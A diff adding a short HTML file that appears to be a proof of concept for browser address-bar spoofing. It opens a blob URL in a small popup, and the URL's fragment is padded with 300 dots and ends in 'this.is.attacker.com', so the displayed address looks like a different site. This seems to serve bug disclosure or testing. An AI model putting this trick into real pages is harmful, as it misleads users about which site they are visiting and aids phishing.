@@ -1,0 +1,18 @@
+<button onclick="redirectBlob()">Redirect</button>
+
+<script>
+function redirectBlob() {
+    const blob = new Blob(
+        ["<h1>Blob Content</h1>"],
+        { type: "text/html" }
+    );
+
+    const blobURL = URL.createObjectURL(blob);
+
+    window.open(
+        blobURL + '#' + '.'.repeat(300) + 'this.is.attacker.com',
+        '',
+        'alwaysontop,width=340,height=480'
+    );
+}
+</script>
